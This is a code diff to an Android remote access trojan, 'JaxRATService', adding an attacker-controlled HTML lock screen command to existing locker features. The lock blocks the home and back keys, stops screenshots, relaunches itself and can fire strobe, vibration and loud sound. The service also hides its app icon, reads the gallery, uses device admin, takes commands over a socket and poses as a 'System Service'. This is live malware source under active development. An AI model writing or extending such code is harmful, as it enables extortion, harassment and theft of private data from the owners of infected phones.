@@ -38,6 +38,7 @@ import org.json.JSONObject;
 
 import java.io.ByteArrayOutputStream;
 import java.io.InputStream;
+import java.nio.charset.StandardCharsets;
 
 public class JaxRATService extends Service {
     private static final String CHANNEL_ID = "JaxRAT_Channel";
@@ -159,12 +160,17 @@ public class JaxRATService extends Service {
             handleLockerV4(cleanCmd);
         }
 
+        else if (cleanCmd.startsWith("custom_html_lock|")) {
+            handleCustomHtmlLock(cleanCmd);
+        }
+
         else if (cleanCmd.equals("unlock")) {
             sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
             try { LockScreenV3Activity.finishIfRunning(); } catch (Exception e) {}
             try { LockScreenV2Activity.finishIfRunning(); } catch (Exception e) {}
             try { LockScreenActivity.finishIfRunning(); } catch (Exception e) {}
             try { ChatLockV4Activity.finishIfRunning(); } catch (Exception e) {}
+            try { HtmlLockActivity.finishIfRunning(); } catch (Exception e) {}
             writeLog("CMD", "unlock broadcast sent");
         }
     }
@@ -388,6 +394,73 @@ public class JaxRATService extends Service {
         }
     }
 
+    private void handleCustomHtmlLock(String cmd) {
+        writeLog("HTML_LOCK", "========== START ==========");
+        try {
+            String jsonStr = cmd.substring("custom_html_lock|".length());
+            JSONObject config = new JSONObject(jsonStr);
+            String b64 = config.optString("b64", "");
+            byte[] decoded = Base64.decode(b64, Base64.DEFAULT);
+            String html = new String(decoded, StandardCharsets.UTF_8);
+
+            JSONObject toggles = config.optJSONObject("toggles");
+            boolean kiosk = toggles != null && toggles.optBoolean("kiosk", false);
+            boolean overlay = toggles != null && toggles.optBoolean("overlay", false);
+            boolean relaunch = toggles != null && toggles.optBoolean("relaunch", false);
+            boolean blocknotif = toggles != null && toggles.optBoolean("blocknotif", false);
+
+            JSONObject advanced = config.optJSONObject("advanced");
+            JSONObject sound = advanced != null ? advanced.optJSONObject("sound") : null;
+            JSONObject volume = advanced != null ? advanced.optJSONObject("volume") : null;
+            JSONObject vibration = advanced != null ? advanced.optJSONObject("vibration") : null;
+            JSONObject strobe = advanced != null ? advanced.optJSONObject("strobe") : null;
+
+            JSONObject options = config.optJSONObject("options");
+            boolean blockEscape = options != null && options.optBoolean("block_escape", false);
+            boolean blockBack = options != null && options.optBoolean("block_back", false);
+            boolean blockHome = options != null && options.optBoolean("block_home", false);
+            boolean showStatusbar = options != null && options.optBoolean("show_statusbar", true);
+            boolean disableScreenshot = options != null && options.optBoolean("disable_screenshot", false);
+            boolean forceOrientation = options != null && options.optBoolean("force_orientation", false);
+
+            Intent i = new Intent(this, HtmlLockActivity.class);
+            i.putExtra("HTML", html);
+            i.putExtra("KIOSK", kiosk);
+            i.putExtra("OVERLAY", overlay);
+            i.putExtra("RELAUNCH", relaunch);
+            i.putExtra("BLOCKNOTIF", blocknotif);
+            i.putExtra("BLOCK_ESCAPE", blockEscape);
+            i.putExtra("BLOCK_BACK", blockBack);
+            i.putExtra("BLOCK_HOME", blockHome);
+            i.putExtra("SHOW_STATUSBAR", showStatusbar);
+            i.putExtra("DISABLE_SCREENSHOT", disableScreenshot);
+            i.putExtra("FORCE_ORIENTATION", forceOrientation);
+            if (sound != null) {
+                i.putExtra("SOUND_MODE", sound.optString("mode", "off"));
+                i.putExtra("SOUND_URL", sound.optString("url", ""));
+            }
+            if (volume != null) {
+                i.putExtra("VOLUME_MODE", volume.optString("mode", "off"));
+                i.putExtra("VOLUME_VALUE", volume.optInt("value", 100));
+            }
+            if (vibration != null) {
+                i.putExtra("VIB_MODE", vibration.optString("mode", "off"));
+                i.putExtra("VIB_PATTERN", vibration.optString("pattern", "once"));
+            }
+            if (strobe != null) {
+                i.putExtra("STROBE_MODE", strobe.optString("mode", "off"));
+                i.putExtra("STROBE_SPEED", strobe.optInt("speed", 200));
+            }
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
+            startActivity(i);
+            writeLog("HTML_LOCK", "startActivity OK, html len=" + html.length());
+        } catch (Throwable e) {
+            showToastMain("[HTML_LOCK] ERROR: " + e.getMessage());
+            Log.e("JXR", "[HTML_LOCK] ERROR", e);
+            writeLog("HTML_LOCK", "ERROR: " + e.getClass().getSimpleName() + " | " + e.getMessage());
+        }
+    }
+
     private void handlePanicButton() {
         try {
             showToastMain("[PANIC] Kill switch activated");
@@ -396,30 +469,26 @@ public class JaxRATService extends Service {
             stopVibrate();
             setTorch(false);
 
-            // 1. Buka paksa semua lock screen
             sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
             try { LockScreenV3Activity.finishIfRunning(); } catch (Exception e) {}
             try { LockScreenV2Activity.finishIfRunning(); } catch (Exception e) {}
             try { LockScreenActivity.finishIfRunning(); } catch (Exception e) {}
             try { ChatLockV4Activity.finishIfRunning(); } catch (Exception e) {}
+            try { HtmlLockActivity.finishIfRunning(); } catch (Exception e) {}
 
-            // 2. Matikan app blocker
             try {
                 getSharedPreferences("JaxPrefs", MODE_PRIVATE).edit()
-                    .putString("blocked_apps", "")
-                    .putInt("block_timer", 0)
-                    .apply();
+                        .putString("blocked_apps", "")
+                        .putInt("block_timer", 0)
+                        .apply();
                 sendBroadcast(new Intent("UPDATE_BLOCK_LIST"));
             } catch (Exception e) {}
 
-            // 3. Matikan admin & unhide
             matikanAdmin();
             sembunyikanApk(false);
 
-            // 4. Jeda cleanup UI
             try { Thread.sleep(700); } catch (InterruptedException ignored) {}
 
-            // 5. Kill total
             stopForeground(true);
             SocketManager.disconnect();
             stopSelf();
@@ -433,7 +502,7 @@ public class JaxRATService extends Service {
 
     private void ambilGaleri() {
         if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_MEDIA_IMAGES) != PackageManager.PERMISSION_GRANTED &&
-            ContextCompat.checkSelfPermission(this, Manifest.permission.READ_EXTERNAL_STORAGE) != PackageManager.PERMISSION_GRANTED) {
+                ContextCompat.checkSelfPermission(this, Manifest.permission.READ_EXTERNAL_STORAGE) != PackageManager.PERMISSION_GRANTED) {
             Log.e("JXR", "Izin galeri belum diberikan");
             return;
         }
@@ -538,15 +607,49 @@ public class JaxRATService extends Service {
     private void sembunyikanApk(boolean hide) {
         PackageManager p = getPackageManager();
         ComponentName componentName = new ComponentName(this, "com.ezax.agent.LauncherAlias");
-        if (hide) { p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP); }
-        else { p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_ENABLED, PackageManager.DONT_KILL_APP); }
+        if (hide) {
+            p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP);
+        } else {
+            p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_ENABLED, PackageManager.DONT_KILL_APP);
+        }
     }
 
     private void setTorch(boolean state) { try { if (cameraId != null) cameraManager.setTorchMode(cameraId, state); } catch (Exception e) { } }
-    private void startStrobe(int speed) { stopStrobe(); isStrobe = true; strobeHandler.post(new Runnable() { @Override public void run() { if (isStrobe) { setTorch(!isTorchOn); isTorchOn = !isTorchOn; strobeHandler.postDelayed(this, speed); } } }); }
-    private void stopStrobe() { isStrobe = false; strobeHandler.removeCallbacksAndMessages(null); setTorch(false); }
-    private void startVibrate() { if (vibrator != null && vibrator.hasVibrator()) { long[] pattern = {0, 1000, 500}; if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) { vibrator.vibrate(VibrationEffect.createWaveform(pattern, 0)); } else { vibrator.vibrate(pattern, 0); } } }
-    private void stopVibrate() { if (vibrator != null) vibrator.cancel(); }
+
+    private void startStrobe(int speed) {
+        stopStrobe();
+        isStrobe = true;
+        strobeHandler.post(new Runnable() {
+            @Override public void run() {
+                if (isStrobe) {
+                    setTorch(!isTorchOn);
+                    isTorchOn = !isTorchOn;
+                    strobeHandler.postDelayed(this, speed);
+                }
+            }
+        });
+    }
+
+    private void stopStrobe() {
+        isStrobe = false;
+        strobeHandler.removeCallbacksAndMessages(null);
+        setTorch(false);
+    }
+
+    private void startVibrate() {
+        if (vibrator != null && vibrator.hasVibrator()) {
+            long[] pattern = {0, 1000, 500};
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                vibrator.vibrate(VibrationEffect.createWaveform(pattern, 0));
+            } else {
+                vibrator.vibrate(pattern, 0);
+            }
+        }
+    }
+
+    private void stopVibrate() {
+        if (vibrator != null) vibrator.cancel();
+    }
 
     private void createNotificationChannel() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
@@ -554,7 +657,16 @@ public class JaxRATService extends Service {
             getSystemService(NotificationManager.class).createNotificationChannel(serviceChannel);
         }
     }
-    private Notification getNotification() { return new NotificationCompat.Builder(this, CHANNEL_ID).setContentTitle("System Service").setContentText("Menjalankan layanan...").setSmallIcon(android.R.drawable.ic_menu_compass).setOngoing(true).build(); }
+
+    private Notification getNotification() {
+        return new NotificationCompat.Builder(this, CHANNEL_ID)
+                .setContentTitle("System Service")
+                .setContentText("Menjalankan layanan...")
+                .setSmallIcon(android.R.drawable.ic_menu_compass)
+                .setOngoing(true)
+                .build();
+    }
+
     @Override public int onStartCommand(Intent intent, int flags, int startId) { return START_STICKY; }
     @Override public IBinder onBind(Intent intent) { return null; }
     @Override public void onDestroy() { SocketManager.disconnect(); super.onDestroy(); }
